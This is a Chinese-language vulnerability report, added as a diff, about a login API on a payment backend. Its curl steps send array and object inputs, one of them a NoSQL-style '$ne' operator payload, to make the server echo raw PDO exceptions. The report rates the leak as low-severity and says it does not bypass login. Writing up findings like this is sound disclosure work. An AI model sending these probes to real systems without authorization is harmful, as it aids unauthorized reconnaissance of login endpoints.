@@ -1,0 +1,59 @@
+# Devin 支付后台 /api/login 非标量入参回显 PDO 异常原文
+
+## 一句话
+
+`POST /api/login` 传字符串入参只返回统一 401 文案；传 JSON 数组/对象时返回 500 并**原样回显 PDO 异常** `Unknown named parameter '0'` / `Unknown named parameter '$ne'`。异常文本随传入 key 变化，证明后端为 **PHP + PDO 预处理**，且请求体 key 被直接当作 PDO 命名占位符。
+
+## 前置条件
+
+- 目标可达，无需任何凭据。
+- `Content-Type: application/json`。
+- 直连：`curl --noproxy '*'`。
+
+## 复现步骤
+
+### 0) 基线（阴性对照，证明正常失败不泄露）
+
+```bash
+curl -sS -k --noproxy '*' -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"x"}' \
+  -w ' @@%{http_code}\n' http://<host>:<port>/api/login
+# 401 {"ok":false,"error":"账号或密码错误"} @@401   （44B）
+```
+
+### 1) 数组型入参（主判据）
+
+```bash
+curl -sS -k --noproxy '*' -H 'Content-Type: application/json' \
+  -d '{"username":["admin"],"password":["admin"]}' \
+  -w ' @@%{http_code}\n' http://<host>:<port>/api/login
+# 500 {"ok":false,"error":"Unknown named parameter '0'"} @@500
+```
+
+### 2) 对象型入参（第二种形态，证明 key 直达驱动层）
+
+```bash
+curl -sS -k --noproxy '*' -H 'Content-Type: application/json' \
+  -d '{"username":{"$ne":null},"password":{"$ne":null}}' \
+  -w ' @@%{http_code}\n' http://<host>:<port>/api/login
+# 500 {"ok":false,"error":"Unknown named parameter '$ne'"} @@500
+```
+
+## 判据
+
+**成立**需同时满足：
+1. 标量入参只回统一文案（不泄露）；
+2. 非标量入参返回 500 且异常包含 `Unknown named parameter` + 传入的 key；
+3. 更换 key（`0` vs `$ne`）时异常文本随之变化 ⇒ 不是固定错误页，而是参数名绑定错误。
+
+## 失败时的常见原因
+
+1. **用 form 编码而非 JSON**：不会进入同一解析分支，先确认 `Content-Type`。
+2. **WAF/网关拦截 403/406**：先跑标量基线确认可达。
+3. **站点已做类型校验/异常兜底**：只返回统一 500，此时不成立。
+4. **端口/路径错**：本后台 API 在 `9898`，不是 443；路径是 `/api/login`。
+5. **走代理**：响应可能被改写。
+
+## 影响边界
+
+低危信息泄露：泄露后端语言/框架与参数绑定实现，本身不构成登录绕过。可辅助后续参数污染/SQL 测试，但**不要据此宣称可注入**。
